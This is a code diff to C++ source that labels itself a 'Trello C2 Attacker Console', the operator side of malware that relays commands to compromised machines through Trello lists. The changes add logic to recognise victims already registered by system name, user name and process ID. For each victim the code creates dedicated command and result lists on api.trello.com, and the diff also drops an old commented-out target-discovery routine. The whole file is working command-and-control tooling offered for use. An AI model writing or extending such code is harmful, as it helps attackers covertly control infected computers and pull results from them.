@@ -169,6 +169,49 @@ void CheckForNewRegistrations() {
             continue;
         }
 
+        // --- NEW: examine the description for existing list IDs ---
+        std::string desc = UnescapeJson(cardDescs[i]); // safe if stored with escapes
+
+        std::cout << "desc: " << desc << std::endl;
+        std::cout << "cardDescs[i]: " << cardDescs[i] << std::endl;
+
+        std::string cmdListId, resListId;
+        bool alreadyRegistered = false;
+
+        if (!desc.empty()) {
+            // Simple extraction of cmdListId and resListId
+            auto extractId = [&](const std::string& key) -> std::string {
+                std::string search = "\"" + key + "\":\"";
+                size_t pos = desc.find(search);
+                if (pos == std::string::npos) return "";
+                pos += search.length();
+                size_t end = desc.find("\"", pos);
+                if (end == std::string::npos) return "";
+                return desc.substr(pos, end - pos);
+            };
+
+            cmdListId = extractId("cmdListId");
+            std::cout << "cmdListId: " << cmdListId << std::endl;
+            resListId = extractId("resListId");
+            std::cout << "resListId: " << resListId << std::endl;
+            if (!cmdListId.empty() && !resListId.empty()) {
+                alreadyRegistered = true;
+            }
+        }
+
+        if (alreadyRegistered) {
+            std::cout << "[*] Target already registered: " << targetKey << std::endl;
+            Target t;
+            t.systemName = sysName;
+            t.userName   = userName;
+            t.pid        = pid;
+            t.cmdListId  = cmdListId;
+            t.resListId  = resListId;
+            targets[targetKey] = t;
+
+            continue; // move to next card
+        }
+
         std::cout << "[*] New registration from: " << targetKey << std::endl;
 
         // Create dedicated lists
@@ -176,9 +219,9 @@ void CheckForNewRegistrations() {
         std::cout << "[*] Creating command list: " << cmdListName << std::endl;
         std::string resListName = sysName + ":" + userName + ":" + pid + ":Results";
         std::cout << "[*] Creating results list: " << resListName << std::endl;
-        std::string cmdListId = CreateTrelloList(BOARD_ID, cmdListName);
+        cmdListId = CreateTrelloList(BOARD_ID, cmdListName);
         std::cout << "cmdListId: " << cmdListId << std::endl;
-        std::string resListId = CreateTrelloList(BOARD_ID, resListName);
+        resListId = CreateTrelloList(BOARD_ID, resListName);
         std::cout << "resListId: " << resListId << std::endl;
 
         if (cmdListId.empty() || resListId.empty()) {
@@ -301,56 +344,6 @@ void DiscoverExistingTargets() {
     std::cout << "[*] Total active targets: " << targets.size() << std::endl;
 }
 
-// // ------------------------------------------------------------
-// // 5. Optional: Discover already provisioned targets on startup
-// // ------------------------------------------------------------
-// void DiscoverExistingTargets() {
-//     std::string boardPath = "/1/boards/" + BOARD_ID + "/lists";
-//     std::wstring wBoardPath = BuildPath(boardPath);
-//     std::string listsJson = HttpGet(L"api.trello.com", wBoardPath.c_str());
-//     if (listsJson.empty()) return;
-
-//     auto ids   = JsonExtractArrayStrings(listsJson, "id");
-//     auto names = JsonExtractArrayStrings(listsJson, "name");
-//     for (size_t i = 0; i < ids.size(); ++i) {
-//         const std::string& name = names[i];
-//         size_t pos = name.find(":Commands");
-//         if (pos == std::string::npos) continue;
-
-//         // baseName = "sys:user:pid"
-//         std::string baseName = name.substr(0, pos);
-//         // Convert to map key (replace ':' with '|')
-//         std::string key = baseName;
-//         std::replace(key.begin(), key.end(), ':', '|');
-
-//         // Find matching Results list
-//         std::string resListName = baseName + ":Results";
-//         std::string resListId;
-//         for (size_t j = 0; j < ids.size(); ++j) {
-//             if (names[j] == resListName) {
-//                 resListId = ids[j];
-//                 break;
-//             }
-//         }
-//         if (resListId.empty()) continue;
-
-//         // Parse the baseName into parts
-//         size_t first  = baseName.find(':');
-//         size_t second = baseName.find(':', first + 1);
-//         if (first == std::string::npos || second == std::string::npos) continue;
-
-//         Target t;
-//         t.systemName = baseName.substr(0, first);
-//         t.userName   = baseName.substr(first + 1, second - first - 1);
-//         t.pid        = baseName.substr(second + 1);
-//         t.cmdListId  = ids[i];
-//         t.resListId  = resListId;
-//         targets[key] = t;
-//         std::cout << "[*] Loaded existing target: " << key << std::endl;
-//     }
-//     std::cout << "[*] Total targets discovered: " << targets.size() << std::endl;
-// }
-
 
 int main() {
     std::cout << "Trello C2 Attacker Console - Multi-Target\n";
@@ -361,7 +354,7 @@ int main() {
 
     // Also check for any new registrations right now
 
-    //CheckForNewRegistrations();
+    // CheckForNewRegistrations();
     DiscoverExistingTargets();
     return 0;
 }
